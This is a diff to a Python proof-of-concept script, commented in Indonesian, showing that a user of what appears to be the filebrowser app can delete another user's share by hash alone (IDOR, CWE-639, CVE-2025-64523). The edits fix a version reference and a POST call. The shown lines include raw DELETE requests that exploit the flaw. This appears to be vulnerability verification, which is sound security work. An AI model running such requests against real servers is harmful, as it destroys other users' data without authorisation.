@@ -3,7 +3,7 @@
 Membuktikan secara independen (permintaan HTTP mentah, tanpa pagar.py) bahwa pengguna A dapat
 MENGHAPUS share milik pengguna B hanya dengan hash B — tanpa memiliki share itu. IDOR/BOLA,
 CWE-639. Dikonfirmasi juga di sumber: v2.23.0 shareDeleteHandler memanggil Share.Delete(hash)
-tanpa cek pemilik; versi terkini (2.63.x) menambah `if link.UserID != d.user.ID && !Perm.Admin`.
+tanpa cek pemilik; 2.45.1 menambah `if link.UserID != d.user.ID && !Perm.Admin` (CVE-2025-64523).
 
 Jalankan dari akar repo:  python -I bukti/filebrowser_gt.py
 """
@@ -53,7 +53,7 @@ def main():
 
         print("A hapus hash ngawur   :", call(base, "DELETE", "/api/share/tidakada123", A)[0],
               "(200 = handler hapus-by-hash tanpa cek keberadaan/pemilik)")
-        st2, b2 = call(base, "POST", "/api/share/pagar.txt", B)
+        st2, b2 = call(base, "POST", "/api/share/pagar.txt", B, {})
         h2 = json.loads(b2)["hash"]
         print("baseline B hapus miliknya:", call(base, "DELETE", "/api/share/" + h2, B)[0], "(sah)")
 
